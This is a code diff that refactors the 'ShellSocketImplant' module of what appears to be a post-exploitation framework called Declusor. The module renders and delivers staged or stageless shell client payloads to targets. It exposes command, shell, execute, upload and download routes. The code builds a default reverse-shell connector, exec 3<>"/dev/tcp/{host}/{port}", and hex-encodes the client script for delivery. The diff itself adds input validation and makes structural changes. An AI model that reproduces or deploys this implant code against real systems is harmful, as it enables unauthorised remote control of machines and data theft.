@@ -2,6 +2,7 @@
 
 from collections.abc import Mapping
 from pathlib import Path
+from types import MappingProxyType
 from typing import Final
 
 from declusor import config, contract, core, util
@@ -10,6 +11,8 @@ from .connection import ShellSocketConnection
 from .renderer import ShellSocketRenderer
 
 _DEFAULT_ROOT = Path(__file__).resolve().parents[2]
+_CLIENT_FILENAME: Final[str] = "shell_socket_client.sh"
+_STAGER_FILENAME: Final[str] = "shell_socket_stager.sh"
 
 
 class ShellSocketConfig(contract.ParsedArguments, total=False):
@@ -33,7 +36,7 @@ class ShellSocketImplant(contract.IImplantExtension[ShellSocketConfig]):
     version = "1.0.0"
     """SemVer version string."""
 
-    author = "github.com/othonhugo"
+    author = "Declusor Team"
     """Author identifier."""
 
     target_runtime = config.TargetRuntime.POSIX_SH.value
@@ -42,16 +45,18 @@ class ShellSocketImplant(contract.IImplantExtension[ShellSocketConfig]):
     options_type = ShellSocketConfig
     """Parsed options schema type."""
 
-    routes = {
-        config.OfficialRoute.LOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.LOAD.value],
-        config.OfficialRoute.COMMAND.value: core.OFFICIAL_ROUTES[config.OfficialRoute.COMMAND.value],
-        config.OfficialRoute.SHELL.value: core.OFFICIAL_ROUTES[config.OfficialRoute.SHELL.value],
-        config.OfficialRoute.UPLOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.UPLOAD.value],
-        config.OfficialRoute.DOWNLOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.DOWNLOAD.value],
-        config.OfficialRoute.EXECUTE.value: core.OFFICIAL_ROUTES[config.OfficialRoute.EXECUTE.value],
-        config.OfficialRoute.INFO.value: core.OFFICIAL_ROUTES[config.OfficialRoute.INFO.value],
-    }
-    """Supported route table mappings."""
+    routes = MappingProxyType(
+        {
+            config.OfficialRoute.LOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.LOAD.value],
+            config.OfficialRoute.COMMAND.value: core.OFFICIAL_ROUTES[config.OfficialRoute.COMMAND.value],
+            config.OfficialRoute.SHELL.value: core.OFFICIAL_ROUTES[config.OfficialRoute.SHELL.value],
+            config.OfficialRoute.UPLOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.UPLOAD.value],
+            config.OfficialRoute.DOWNLOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.DOWNLOAD.value],
+            config.OfficialRoute.EXECUTE.value: core.OFFICIAL_ROUTES[config.OfficialRoute.EXECUTE.value],
+            config.OfficialRoute.INFO.value: core.OFFICIAL_ROUTES[config.OfficialRoute.INFO.value],
+        }
+    )
+    """Immutable supported route table mappings."""
 
     supported_launcher_kinds: frozenset[config.LauncherKind] = frozenset(
         {
@@ -103,8 +108,8 @@ class ShellSocketImplant(contract.IImplantExtension[ShellSocketConfig]):
 
         core.validate_implant_launchers(
             implant_config,
-            client_filename="shell_socket_client.sh",
-            stager_filename="shell_socket_stager.sh",
+            client_filename=_CLIENT_FILENAME,
+            stager_filename=_STAGER_FILENAME,
         )
 
     @classmethod
@@ -138,7 +143,14 @@ class ShellSocketRuntime(contract.IImplantRuntime):
         *,
         client_connector: str = "",
     ) -> None:
-        """Initialize shell implant runtime with active configuration, renderer, and processor."""
+        """Initialize shell implant runtime with active configuration, renderer, and processor.
+
+        Raises:
+            TypeError: If ``implant_config`` is ``None``.
+        """
+
+        if implant_config is None:
+            raise TypeError("ShellSocketRuntime: 'implant_config' cannot be None.")
 
         self._implant_config = implant_config
         self._client_connector = client_connector
@@ -172,7 +184,7 @@ class ShellSocketRuntime(contract.IImplantRuntime):
         )
 
     def bootstrap_stage1(self, raw_transport: contract.ITransport, /) -> None:
-        """Transmit the Stage-1 shell client (with connector) over the raw transport."""
+        """Transmit the null-terminated Stage-1 shell client (with connector) over the raw transport."""
 
         if self._implant_config.launcher_kind is not config.LauncherKind.STAGED:
             return
@@ -183,18 +195,20 @@ class ShellSocketRuntime(contract.IImplantRuntime):
             kind=config.LauncherKind.STAGELESS,
             client_connector=self._client_connector,
         )
-        stage1_payload = core.decode_staged_payload(stageless_bytes)
-        raw_transport.write(stage1_payload + b"\0")
+        stage1_payload = util.decode_hex_bytes(stageless_bytes)
+        util.validate_null_free(stage1_payload, label="Stage-1 shell payload")
+        raw_transport.write(stage1_payload + b"\x00")
 
     def create_connection(self, transport: contract.ITransport, /) -> contract.IConnection:
         """Create a shell_socket connection for an accepted transport channel."""
+
+        timeout = self._implant_config.timeout if self._implant_config.timeout is not None else config.DEFAULT_CONNECTION_TIMEOUT
 
         return ShellSocketConnection(
             transport,
             self._renderer,
             self._processor,
-            timeout=self._implant_config.timeout or config.DEFAULT_CONNECTION_TIMEOUT,
-            stage1_payload=None,
+            timeout=timeout,
         )
 
 
@@ -229,44 +243,53 @@ class ShellSocketProcessor(core.AssetProcessor):
         """Read, interpolate, and render the client launcher script."""
 
         del acknowledge
-        connector = client_connector.strip() if client_connector else f'exec 3<>"/dev/tcp/{host}/{port}" || exit 1'
+        validated_host = util.validate_host(host, label="Host")
+        validated_port = util.validate_port(port, label="Port")
 
         if kind is config.LauncherKind.STAGED:
-            stager_path = self._filesystem.launchers / "shell_socket_stager.sh"
+            return self._render_staged_launcher(validated_host, validated_port)
 
-            try:
-                stager_template = stager_path.read_text(encoding="utf-8")
-            except OSError as error:
-                raise config.ConnectionError(f"Failed to read stager script: {error}") from error
+        connector = client_connector.strip() if client_connector else f'exec 3<>"/dev/tcp/{validated_host}/{validated_port}" || exit 1'
 
-            rendered = util.format_template(
-                stager_template,
-                HOST=host,
-                PORT=str(port),
-                DECLUSOR_HOST=host,
-                DECLUSOR_PORT=str(port),
-            )
+        return self._render_stageless_launcher(validated_host, validated_port, connector=connector)
 
-            return rendered.strip().encode("utf-8")
+    def _render_staged_launcher(self, host: str, port: int) -> bytes:
+        """Render the lightweight Stage-0 shell stager script."""
 
-        launcher_path = self._filesystem.launchers / "shell_socket_client.sh"
+        stager_path = self._filesystem.launchers / _STAGER_FILENAME
 
         try:
-            client_script_template = launcher_path.read_text(encoding="utf-8")
-        except OSError as error:
-            raise config.ConnectionError(f"Failed to read client script: {error}") from error
+            stager_template = util.load_text_file(stager_path)
+        except config.StorageValidationError as error:
+            raise config.LauncherDeliveryError(f"Failed to read stager script: {error}", output_path=stager_path) from error
 
-        with_connector = client_script_template.replace(": # DECLUSOR_TRANSPORT_CONNECTOR", connector).replace(
+        rendered = util.format_template(
+            stager_template,
+            DECLUSOR_HOST=host,
+            DECLUSOR_PORT=str(port),
+        )
+
+        return rendered.strip().encode("utf-8")
+
+    def _render_stageless_launcher(self, host: str, port: int, *, connector: str) -> bytes:
+        """Render and hex-encode the monolithic shell client script."""
+
+        launcher_path = self._filesystem.launchers / _CLIENT_FILENAME
+
+        try:
+            client_script_template = util.load_text_file(launcher_path)
+        except config.StorageValidationError as error:
+            raise config.LauncherDeliveryError(f"Failed to read client script: {error}", output_path=launcher_path) from error
+
+        # Substitute launcher placeholders first so '$' tokens inside connector remain untouched.
+        rendered = util.format_template(
+            client_script_template,
+            DECLUSOR_HOST=host,
+            DECLUSOR_PORT=str(port),
+        )
+        with_connector = rendered.replace(": # DECLUSOR_TRANSPORT_CONNECTOR", connector).replace(
             "# DECLUSOR_TRANSPORT_CONNECTOR",
             connector,
         )
-        rendered = util.format_template(
-            with_connector,
-            DECLUSOR_HOST=host,
-            DECLUSOR_PORT=str(port),
-            DECLUSOR_TRANSPORT_CONNECTOR=connector,
-        )
 
-        encoded = rendered.strip().encode("utf-8").hex()
-
-        return encoded.encode("ascii")
+        return with_connector.strip().encode("utf-8").hex().encode("ascii")
